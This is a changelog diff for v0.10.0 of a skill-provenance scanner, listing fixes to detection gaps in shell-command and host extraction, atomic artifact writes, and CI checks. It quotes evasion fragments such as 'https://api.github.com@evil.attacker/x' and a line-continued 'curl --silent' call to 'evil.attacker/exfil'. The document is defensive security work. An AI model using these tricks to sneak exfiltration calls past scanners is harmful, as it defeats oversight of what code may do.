@@ -4,6 +4,62 @@ All notable changes to this project are documented here. The format is based on
 [Keep a Changelog](https://keepachangelog.com/en/1.1.0/), and this project
 adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0.html).
 
+## [0.10.0] - 2026-12-26
+
+Closes eight verified scanner, artifact-write and verification gaps found by
+post-ship review of v0.9.0.
+
+### Fixed
+
+- **Shell commands chained after a control operator are exec.** `execNamesIn`
+  extracted only the line-leading command, so `echo starting && curl ...`,
+  `echo starting; curl ...`, `if true; then curl ...; fi` and
+  `git ... && curl ...` recorded no curl hit when the line led with a builtin or
+  keyword; an `exec:false` skill verified green. Shell lines are now split on
+  `&&`, `||` and `;`, leading control keywords are stripped, and every segment's
+  leading command is recorded. Non-shell code keeps its operators untouched.
+- **Host extraction is authority-aware after URL userinfo.**
+  `https://api.github.com@evil.attacker/x`, its `:443` variant, `https://user:pass@host/x`
+  and the schemeless `curl api.github.com@host/x` form recorded the allowlisted
+  prefix before the `@` (or a bogus userinfo token) instead of the real host.
+  Both `hostRe` and `schemelessHostRe` now skip an optional userinfo component
+  and capture the authority host that follows it.
+- **Artifact writes are atomic.** Manifest, SBOM, bundle and key files used
+  `os.WriteFile` directly, truncating an existing destination before writing; a
+  failed regeneration left a truncated manifest, and `skillprov manifest` wrote
+  the manifest before the SBOM, pairing a new manifest with a stale SBOM on an
+  SBOM failure. Writes now stage a sibling temp file, sync and rename it into
+  place, and `skillprov manifest` stages both manifest and SBOM before replacing
+  either.
+- **VCS metadata is not skill content.** `DigestDir` and `Scan` walked `.git`,
+  `.hg` and `.svn`, so a routine `origin` URL in `.git/config` invented the
+  remote host as an observed capability and any clone/commit broke the content
+  lock. Both walks now skip VCS metadata directories.
+- **Shell line continuations keep host extraction.** A backslash-newline split
+  `curl --silent \` / `  evil.attacker/exfil` into two physical lines with no
+  host hit, so a finite host allowlist verified green. Shell continuations are
+  now joined into one logical line, attributed to the first physical line.
+- **An unterminated SKILL.md frontmatter fails closed.** `extractFrontmatter`
+  returned nil for an opened `---` with no closing line, silently wiping
+  declarations, while `scanFile` skipped every remaining line; manifest and
+  verify could PASS fenced code. The parser now returns a
+  `SKILL.md frontmatter: missing closing ---` error and `scanFile` reuses the
+  same boundary instead of duplicating detection.
+- **The verify Action fails closed on whitespace-only `skill-dirs`.**
+  `${dirs// }` stripped only ASCII spaces, so a newline- or tab-only list ran
+  the verify loop zero times and exited 0. The guard now removes all
+  `[:space:]` before deciding whether to fall back to `skill-dir` or exit 1.
+- **`verify --no-color` emits no ANSI escapes.** The reverse-video sequence
+  `\033[7m` was hardcoded outside the toggled color variables, so `--no-color`
+  still emitted `ESC [ 7 m` on both PASS and REJECTED. The sequence is now a
+  toggled variable and empty under `--no-color`.
+
+### Changed
+
+- Every version surface is bumped in lockstep to 0.10.0 (VERSION, README badges
+  and scope notes, CHANGELOG, `web/site.json` content versions and footer, and
+  the demo record). The recorded demo output is unchanged on the v0.10.0 binary.
+
 ## [0.9.0] - 2026-11-21
 
 Closes four verified scanner defects found by post-ship review of v0.8.0: two
